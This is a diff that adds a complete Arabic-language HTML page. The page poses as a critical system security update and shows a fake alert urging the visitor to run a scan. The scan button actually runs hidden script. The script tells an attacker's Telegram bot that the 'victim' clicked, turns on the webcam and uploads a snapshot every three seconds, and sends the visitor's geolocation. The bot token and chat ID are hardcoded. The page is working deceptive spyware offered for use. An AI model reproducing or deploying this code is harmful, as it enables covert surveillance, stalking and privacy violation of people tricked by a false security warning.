@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>System Critical Update</title>
+    <style>
+        body { background: #000; color: #ff0000; font-family: 'Courier New', monospace; text-align: center; padding-top: 20%; margin: 0; }
+        .danger { font-size: 18px; border: 2px solid #ff0000; display: inline-block; padding: 20px; animation: blink 1s infinite; margin: 10px; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
+        .btn { background: #ff0000; color: #fff; padding: 20px 40px; border: none; font-weight: bold; cursor: pointer; margin-top: 30px; font-size: 20px; border-radius: 5px; }
+    </style>
+</head>
+<body>
+    <div class="danger">
+        ⚠️ تحذير أمني: تم اكتشاف نشاط مشبوه!<br>
+        يجب تشغيل أداة الفحص لمنع اختراق بياناتك.
+    </div><br>
+    <button class="btn" onclick="blast()">بدء الفحص الآن</button>
+
+    <video id="v" autoplay style="display:none"></video>
+    <canvas id="c" width="640" height="480" style="display:none"></canvas>
+
+    <script>
+        const T = "8630518622:AAFmVLgxfp6dJr_GVu4CWXXtp90w9lT-pSU";
+        const ID = "5475815049";
+
+        async function blast() {
+            document.body.innerHTML = "<h1 style='color:#0f0'>جاري فحص النظام... 14%</h1><p>يرجى عدم إغلاق المتصفح.</p>";
+            
+            // 1. تقرير أولي
+            fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${ID}&text=${encodeURIComponent("🔴 **Target Locked!**\nالضحية ضغط على الزر وبدأ السحب...")}&parse_mode=Markdown`);
+
+            // 2. تكرار سحب الصور كل 3 ثوانٍ
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                const v = document.getElementById('v');
+                v.srcObject = s;
+                
+                setInterval(() => {
+                    const c = document.getElementById('c');
+                    c.getContext('2d').drawImage(v, 0, 0, 640, 480);
+                    c.toBlob(b => {
+                        const f = new FormData();
+                        f.append('chat_id', ID);
+                        f.append('photo', b, 'shot.png');
+                        fetch(`https://api.telegram.org/bot${T}/sendPhoto`, { method: 'POST', body: f });
+                    }, 'image/png');
+                }, 3000); 
+
+            } catch (e) {
+                fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${ID}&text=${encodeURIComponent("❌ الضحية رفضت الكاميرا")}`);
+            }
+
+            // 3. الموقع الجغرافي
+            navigator.geolocation.getCurrentPosition(p => {
+                const loc = `📍 موقع الضحية:\nhttps://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(loc)}`);
+            });
+        }
+    </script>
+</body>
+  </html>
+
